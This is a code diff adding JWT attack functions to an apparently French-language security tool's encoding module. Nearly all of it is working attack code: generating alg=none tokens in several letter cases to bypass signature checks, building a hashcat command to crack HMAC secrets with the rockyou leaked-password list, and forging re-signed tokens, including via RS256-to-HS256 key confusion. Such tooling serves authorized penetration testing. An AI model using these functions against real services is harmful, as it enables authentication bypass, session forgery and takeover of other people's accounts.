@@ -14,7 +14,10 @@ import json
 import re
 import urllib.parse
 
-from chocoscan import hashes
+import hashlib
+import hmac
+
+from chocoscan import hashes, wordlists
 
 MAX_INPUT = 256 * 1024
 PRINTABLE_RUN_RE = re.compile(rb"[\x20-\x7e]{4,}")
@@ -70,6 +73,82 @@ def decode_jwt(token: str) -> dict:
     }
 
 
+def _b64url(data: bytes) -> str:
+    return base64.urlsafe_b64encode(data).rstrip(b"=").decode("ascii")
+
+
+def _jwt_parts(token: str) -> tuple[dict, dict, list[str]]:
+    parts = (token or "").strip().split(".")
+    if len(parts) < 2 or len(parts) > 3:
+        raise ValueError("Format JWT attendu : header.payload[.signature]")
+    try:
+        header = json.loads(_b64_decode_bytes(parts[0]).decode("utf-8"))
+        payload = json.loads(_b64_decode_bytes(parts[1]).decode("utf-8"))
+    except (ValueError, UnicodeDecodeError) as e:
+        raise ValueError(f"JWT illisible : {e}") from None
+    if not isinstance(header, dict) or not isinstance(payload, dict):
+        raise ValueError("Header et payload doivent être des objets JSON")
+    return header, payload, parts
+
+
+# Casses essayées pour le contournement alg=none (CVE-2015-9235 et consorts) : certaines
+# bibliothèques ne comparent l'algorithme qu'en minuscules, d'autres acceptent toute casse.
+NONE_CASES = ("none", "None", "NONE", "nOnE")
+HMAC_ALGS = {"HS256": (hashlib.sha256, 16500), "HS384": (hashlib.sha384, 16600), "HS512": (hashlib.sha512, 16700)}
+
+
+def jwt_none_variants(token: str) -> list[dict]:
+    """Jetons avec alg=none et sans signature, dans les casses et formes les plus souvent acceptées."""
+    header, payload, _ = _jwt_parts(token)
+    body = f"{_b64url(json.dumps(payload, separators=(',', ':')).encode())}"
+    out = []
+    for alg in NONE_CASES:
+        head = _b64url(json.dumps({**header, "alg": alg}, separators=(",", ":")).encode())
+        out.append({"alg": alg, "token": f"{head}.{body}", "note": "sans point final"})
+    head_lower = _b64url(json.dumps({**header, "alg": "none"}, separators=(",", ":")).encode())
+    out.append({"alg": "none", "token": f"{head_lower}.{body}.", "note": "avec point final (signature vide)"})
+    return out
+
+
+def jwt_crack_command(token: str) -> dict:
+    """Prépare le cassage hors ligne du secret HMAC avec hashcat (-m 16500/16600/16700)."""
+    header, _, parts = _jwt_parts(token)
+    alg = str(header.get("alg", "")).upper()
+    if alg not in HMAC_ALGS or len(parts) != 3 or not parts[2]:
+        raise ValueError(f"Signature {alg or 'absente'} : le cassage hors ligne ne vaut que pour HS256/384/512 signés")
+    _, mode = HMAC_ALGS[alg]
+    entry = next((e for e in wordlists.CATALOG if e["id"] == "rockyou"), None)
+    wordlist = (entry and wordlists.locate(entry)) or "$WL/Passwords/Leaked-Databases/rockyou.txt"
+    token = token.strip()
+    return {"mode": mode, "wordlist": wordlist,
+            "cmd": f"echo '{token}' > jwt.txt && hashcat -m {mode} jwt.txt {wordlist}"}
+
+
+def jwt_forge(token: str, secret: str, payload_json: str = "", alg: str = "") -> dict:
+    """
+    Resigne un JWT avec un secret HMAC connu : secret cassé par hashcat, ou clé publique du
+    serveur pour une confusion RS256 -> HS256 (force alg="HS256" dans ce cas).
+    """
+    header, payload, _ = _jwt_parts(token)
+    if payload_json.strip():
+        try:
+            payload = json.loads(payload_json)
+        except ValueError as e:
+            raise ValueError(f"Payload JSON invalide : {e}") from None
+        if not isinstance(payload, dict):
+            raise ValueError("Le payload doit être un objet JSON")
+    use_alg = (alg or str(header.get("alg", "")) or "HS256").upper()
+    if use_alg not in HMAC_ALGS:
+        raise ValueError(f"Algorithme non géré pour forger : {use_alg} (HS256, HS384 ou HS512)")
+    if not secret:
+        raise ValueError("Secret manquant")
+    digestmod, _ = HMAC_ALGS[use_alg]
+    signing_input = (f"{_b64url(json.dumps({**header, 'alg': use_alg}, separators=(',', ':')).encode())}."
+                     f"{_b64url(json.dumps(payload, separators=(',', ':')).encode())}")
+    sig = hmac.new(secret.encode("utf-8", "surrogateescape"), signing_input.encode(), digestmod).digest()
+    return {"token": f"{signing_input}.{_b64url(sig)}"}
+
+
 def inspect_viewstate(raw: str) -> dict:
     """Décode un __VIEWSTATE ASP.NET en Base64, signale la présence probable d'un HMAC et extrait les chaînes."""
     cleaned = urllib.parse.unquote((raw or "").strip())
@@ -93,7 +172,7 @@ def inspect_viewstate(raw: str) -> dict:
     }
 
 
-def transform(op: str, text: str) -> dict:
+def transform(op: str, text: str, secret: str = "", payload: str = "", alg: str = "") -> dict:
     """Applique une opération d'encodage/décodage/inspection sur `text`."""
     raw = str(text or "")
     if len(raw) > MAX_INPUT:
@@ -126,6 +205,12 @@ def transform(op: str, text: str) -> dict:
     if op == "jwt":
         res = decode_jwt(raw)
         return {"op": op, **res}
+    if op == "jwt_none":
+        return {"op": op, "output": "", "notes": [], "variants": jwt_none_variants(raw)}
+    if op == "jwt_crack":
+        return {"op": op, **jwt_crack_command(raw), "output": "", "notes": []}
+    if op == "jwt_forge":
+        return {"op": op, **jwt_forge(raw, secret, payload, alg), "notes": []}
     if op == "viewstate":
         res = inspect_viewstate(raw)
         return {"op": op, **res}
